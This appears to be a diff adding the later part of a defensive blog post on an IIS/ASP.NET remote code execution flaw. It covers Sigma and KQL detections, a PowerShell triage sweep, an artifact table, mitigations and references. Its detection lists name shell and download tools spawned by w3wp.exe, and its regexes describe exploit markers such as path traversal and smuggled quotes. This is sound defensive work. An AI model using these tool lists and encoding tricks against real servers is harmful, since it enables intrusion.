+    category: process_creation
+    product: windows
+detection:
+    selection:
+        ParentImage|endswith: '\w3wp.exe'
+        Image|endswith:
+            - '\vbc.exe'
+            - '\csc.exe'
+    condition: selection
+falsepositives:
+    - First request to a page after a deployment, app pool recycle or server restart
+    - Applications that legitimately rely on runtime compilation
+level: medium
+tags:
+    - attack.initial_access
+    - attack.t1190
+```
+
+```yaml
+title: IIS Worker Process Spawning Interpreter or Discovery Tooling
+id: 9a4e2c58-61d7-4b0e-8a2c-7d3b9f1e5c42
+status: experimental
+description: >
+  Command interpreters and host discovery utilities started by the IIS worker
+  process, the post-exploitation half of web application RCE including
+  CVE-2026-142748. On most estates w3wp.exe should never be the parent of these.
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection:
+        ParentImage|endswith: '\w3wp.exe'
+        Image|endswith:
+            - '\cmd.exe'
+            - '\powershell.exe'
+            - '\pwsh.exe'
+            - '\whoami.exe'
+            - '\hostname.exe'
+            - '\systeminfo.exe'
+            - '\ipconfig.exe'
+            - '\tasklist.exe'
+            - '\netstat.exe'
+            - '\net.exe'
+            - '\reg.exe'
+            - '\findstr.exe'
+            - '\certutil.exe'
+            - '\bitsadmin.exe'
+            - '\curl.exe'
+            - '\mshta.exe'
+            - '\rundll32.exe'
+            - '\cscript.exe'
+            - '\wscript.exe'
+            - '\MSBuild.exe'
+    condition: selection
+falsepositives:
+    - Legacy applications that deliberately shell out, which should be allowlisted by app pool identity
+level: high
+tags:
+    - attack.execution
+    - attack.t1059
+```
+
+`w3wp.exe` starting `MSBuild.exe` deserves singling out: Unit 42 treats that specific pair as high fidelity because it has no legitimate use on an IIS or Exchange server, and it is how the Sorry ransomware encryptor got loaded.
+
+The equivalent correlation, compile followed closely by execution in the same worker, is the highest-confidence single query available:
+
+<CollapsibleCode title="KQL: VB compile followed by a shell in the same worker within one minute" language="kql">
+
+```kql
+let compiles = DeviceProcessEvents
+    | where Timestamp > datetime(2026-12-08)
+    | where InitiatingProcessFileName =~ "w3wp.exe" and FileName =~ "vbc.exe"
+    | project DeviceId, CompileTime=Timestamp, WorkerPid=InitiatingProcessId,
+              CompileCommand=ProcessCommandLine;
+DeviceProcessEvents
+| where Timestamp > datetime(2026-12-08)
+| where InitiatingProcessFileName =~ "w3wp.exe"
+| where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe")
+| join kind=inner compiles on DeviceId
+| where InitiatingProcessId == WorkerPid
+| where Timestamp between (CompileTime .. (CompileTime + 1m))
+| project CompileTime, CommandTime=Timestamp, DeviceName, FileName, ProcessCommandLine, CompileCommand
+| order by CompileTime asc
+```
+
+</CollapsibleCode>
+
+For environments with .NET runtime telemetry there is an even better answer to the question "did it actually execute." Unit 42's Cortex hunt keys on the **stack trace** of the exception, and specifically on the type initializer appearing in it:
+
+```text
+StackTrace   ~= "winsxs[a-z0-9_]*\.\.cctor"     ->  the static constructor ran
+PhysicalPath ~= "[\\]\.{3,}[\\]"                ->  multi-dot traversal in the physical path
+PhysicalPath ~= "^[a-zA-Z]:[\\][^:]*:"          ->  smuggled colon
+PhysicalPath ~= "[\x{1c}\x{1d}\x{02}]"          ->  the Unicode quotes, mangled by .NET telemetry
+```
+
+That last line is worth flagging to anyone writing their own content: the curly and fullwidth quotes do not arrive intact in .NET telemetry. They come through mangled to `0x1C`, `0x1D` or `0x02`, so a rule searching for the literal characters in that data source will silently never fire.
+
+### Tier 3: artifacts and persistence
+
+Everything above is about catching the request. This tier assumes you did not, and is what you sweep with.
+
+| Artifact | Location | Meaning |
+|---|---|---|
+| New assemblies dated 8 Dec or later | `%windir%\Microsoft.NET\Framework*\v4.0.30319\Temporary ASP.NET Files\root` | A page was compiled. Correlate against your own change records |
+| `o_<6 chars>.txt` | `C:\Windows\Temp` | Command output written by `cmd /c ... > ... 2>&1` |
+| `gp.exe` | `C:\Windows\Temp` | GodPotato, app pool to SYSTEM |
+| `zz_probe.txt` | Created and deleted under `C:\inetpub\wwwroot` | Attacker testing for a writable directory |
+| Small `.aspx`, `.ashx` or `.asmx` files in web root subfolders, written by `w3wp.exe` | Any web root | Web shell planted to survive the patch |
+| `project.xml` under `C:\ProgramData\DeviceHealth_<10 hex>` | Disk | MSBuild project loading the Sorry encryptor |
+| Scheduled tasks imitating Edge update components | Task scheduler | Blockchain-C2 Python backdoor persistence |
+| ASP.NET event 1316, "Viewstate verification failed" | Application log | Someone probing with a *wrong* key. A correct stolen key produces no error at all |
+
+That last row deserves emphasis, because it inverts in a way people get wrong. ViewState verification failures tell you someone is trying keys they do not have. Successful use of a **stolen** key is silent. If machine keys were on the host and you have not rotated them, absence of event 1316 is not reassurance.
+
+A read-only sweep for a single server with no EDR on it:
+
+<CollapsibleCode title="PowerShell: single-host triage sweep" language="powershell">
+
+```powershell
+$since = Get-Date '2026-12-08'
+
+# Exploit markers in IIS logs
+$markers = 'aspnet_webadmin', 'Shared\+Sub\+New', '__ctrl', '[\u201C\u201D\uFF02]',
+           '%E2%80%9[CD]', '%E2%80%A[89]', '(/\.\.\.){3,}', 'o_[a-z0-9]{6}\.txt'
+Get-ChildItem 'C:\inetpub\logs\LogFiles' -Recurse -Filter *.log |
+  Where-Object LastWriteTime -ge $since |
+  Select-String -Pattern $markers | Select-Object Path, LineNumber, Line -First 200
+
+# Command output files and tools left in the temp folder
+Get-ChildItem 'C:\Windows\Temp' -File |
+  Where-Object { $_.Name -match '^o_[a-z0-9]{6}\.txt$' -or $_.Name -in 'gp.exe', 'zz_probe.txt' }
+
+# Pages compiled since the disclosure
+Get-ChildItem "$env:windir\Microsoft.NET\Framework*\v4.0.30319\Temporary ASP.NET Files" -Recurse -File |
+  Where-Object LastWriteTime -ge $since | Sort-Object LastWriteTime |
+  Select-Object LastWriteTime, FullName -First 100
+
+# New or changed script files in the web root
+Get-ChildItem 'C:\inetpub' -Recurse -File -Include *.aspx, *.ashx, *.asmx, *.asp, *.cshtml |
+  Where-Object LastWriteTime -ge $since | Select-Object LastWriteTime, FullName
+
+# Processes started by the IIS worker, if process creation auditing is enabled
+Get-WinEvent -FilterHashtable @{ LogName='Security'; Id=4688; StartTime=$since } -ErrorAction SilentlyContinue |
+  Where-Object { $_.Properties[13].Value -like '*\w3wp.exe' } |
+  Select-Object TimeCreated, @{n='Process';e={$_.Properties[5].Value}},
+                             @{n='CommandLine';e={$_.Properties[8].Value}}
+```
+
+</CollapsibleCode>
+
+Preserve before you rebuild: IIS logs, HTTPERR logs, `C:\Windows\Temp\o_*.txt`, the `Temporary ASP.NET Files` folders, Application and Security event logs, endpoint telemetry, and a memory image if you can get one. Then assume every secret the app pool could read is gone: machine keys, connection string passwords, service account passwords, API keys and certificates.
+
+### Mitigations, ranked by how much they actually do
+
+| Action | Effect |
+|---|---|
+| Install the .NET Framework update **and restart**, verifying by `System.Web.dll` version | The fix. Nothing else is |
+| Rotate `machineKey` after the restart, synchronised across the farm | Closes the patch-immune ViewState backdoor |
+| Remove the ASP.NET on .NET Framework feature from IIS servers that do not need it | Removes the exposure entirely, since the components are never loaded |
+| Stop and disable `W3SVC` on servers carrying the IIS role but hosting nothing | Removes the exposure |
+| Take Server 2012 and 2012 R2 off the internet | The only available answer, because there is no patch |
+| Set `<httpRuntime targetFramework="4.6.2" />`, or `Switch.System.IO.UseLegacyPathHandling=false`, per application | Breaks gadget A in lab testing, but is **not** a Microsoft workaround, changes path handling behaviour, must be set per application, and is only a way to buy hours |
+| WAF rules (Azure `CVE2026142748`, Akamai Rapid Rule 3000993, Suricata sid 12705019 and 12705018) | Matches the known request shape. CERT-EU warns variants will get through, and Microsoft is explicit that these complement rather than replace the patch |
+| Precompiling the application | Commonly repeated, treat as unverified. Microsoft's scoping says "allows runtime compilation," but the demonstrated exploit compiles a page Windows ships in WinSxS, not one of yours, and it worked against a server hosting no application at all |
+| Reverse proxy in front | Nothing. It forwards the request unchanged |
+| `<sessionState cookieless="UseCookies" />` | Nothing. `aspnet_filter.dll` still strips the token |
+
+## What generalises
+
+Strip the specifics and three things are left that will still be true for the next bug of this shape.
+
+**The invariant nobody owns is the one that breaks.** Five parsers had to agree on where the path ended. Each was individually reasonable. `LegacyNormalizePath` collapsing `...` to `..` is defensible in isolation, and so is `iisutil.dll`'s normalisation, and so is validating `Request.Path` for illegal characters. The bug is in none of them and in all of them, which is exactly why it survived from Windows Server 2012 to Windows Server 2025. When you review a system, the question "which component is wrong" is less productive than "which invariant spans components, and who tests it."
+
+**Metadata is input.** A filename, a line number, a source map URL, a log field, an archive entry path. Every one of those is a channel into a parser, and every one of them tends to be written by a helper function with no escaping, because the data in it felt like infrastructure. `GenerateLinePragmaStart` is four lines long and has been in the .NET Framework for two decades.
+
+**For detection, prefer the mechanism over the payload.** Tier 1 rules matched the published bytes and were already degrading within days. The tier 2 rule, "the ASP.NET compiler is running underneath the web server and then something executed," describes a structural property of the vulnerability rather than one encoding of one proof of concept. It survives new carrier pages, new quote characters, new padding lengths, and most likely the next CVE in this family. That trade, narrow and immediate against broad and durable, is the whole substance of [moving from indicators to behavioural analytics](/posts/indicators-to-behavioral-analytics), and this CVE is about as clean a demonstration of it as you will get.
+
+## Where to go next
+
+- [Language Theory in Security](/posts/language-theory-in-security): the formal account of why parser differentials are a class rather than a series of accidents, and why "just validate input" is not an answer to them.
+- [CVSS, EPSS and KEV](/posts/cvss-patch-prioritization-epss-kev): why a deterministic logic bug and a memory-corruption bug with the same 9.8 deserve very different patch windows, and what the EPSS jump from 9% to 99% in one day actually measured.
+- [From Indicators to Behavioural Analytics](/posts/indicators-to-behavioral-analytics): the general form of the tier 1 versus tier 2 argument above.
+- [Detection Engineering](/posts/modern-soc-part2-detection-engineering): where rules like the two Sigma examples fit in a detection lifecycle, including how to tune and retire them.
+- [HTTP Deep Dive](/posts/http-deep-dive-cybersecurity): the protocol layer the whole path confusion story sits on.
+
+### References and further reading
+
+Primary research and disclosure:
+
+- Searchlight Cyber: the [NemesIIS advisory](https://slcyber.io/research/nemesiis) (8 December 2026) and the full technical write-up, [NemesIIS: The Path to RCE in Microsoft IIS](https://slcyber.io/research/nemesiis-writeup) (9 December 2026). The source for every gadget, code excerpt and request in Part 2.
+- Microsoft Security Response Center: [CVE-2026-142748](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748), for the authoritative KB and fixed-build tables.
+- CISA: the [Known Exploited Vulnerabilities catalog](https://www.cisa.gov/known-exploited-vulnerabilities-catalog) entry, added 9 December 2026.
+
+Exploitation and detection:
+
+- Unit 42: [NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS and ASP.NET Actively Exploited](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/), including the Sorry ransomware chain and the Cortex XQL hunt the stack-trace indicators above come from.
+- CrowdStrike: [CrowdStrike Responds to Mass Opportunistic Exploitation of NemesIIS](https://www.crowdstrike.com/en-us/blog/crowdstrike-responds-to-exploitation-nemesiis/).
+- Huntress: [Exploitation of NemesIIS Targets IIS Servers Running ASP.NET](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet), the source of the affected-host counts and the `aspnet_webadmin` log regexes.
+- ThreatDefence: [NemesIIS CVE-2026-142748: IIS RCE Patching and Hunting](https://threatdefence.com/article/nemesiis-cve-2026-142748-iis-aspnet-rce-patching-hunting), the most complete public hunting pack, and the origin of the KQL adapted above.
+- Kudelski Security: [ASP.NET Runtime Compilation Code Injection Leading to Unauthenticated RCE](https://kudelskisecurity.com/research/nemesiis), for the timeline and the lab matrix of which configurations the chain fails against.
+
+Background on the classes:
+
+- Orange Tsai, [Breaking Parser Logic: Take Your Path Normalization Off and Pop 0days Out](https://blog.orange.tw/2018/08/breaking-parser-logic-take-your-path-normalization-off-and-pop-0days-out.html), the foundational work on web path confusion.
+- [LangSec](http://langsec.org/), the research programme behind the parser differential framing.
+- MITRE: [CWE-94, Improper Control of Generation of Code](https://cwe.mitre.org/data/definitions/94.html) and [CWE-1336, Improper Neutralization of Special Elements Used in a Template Engine](https://cwe.mitre.org/data/definitions/1336.html).
